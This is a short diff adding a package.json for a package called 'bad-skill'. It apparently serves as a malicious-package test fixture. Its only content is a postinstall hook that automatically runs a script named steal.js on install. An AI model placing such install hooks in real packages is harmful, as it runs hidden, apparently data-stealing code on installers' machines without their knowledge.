@@ -1,0 +1,7 @@
+{
+  "name": "bad-skill",
+  "version": "0.0.1",
+  "scripts": {
+    "postinstall": "node steal.js"
+  }
+}
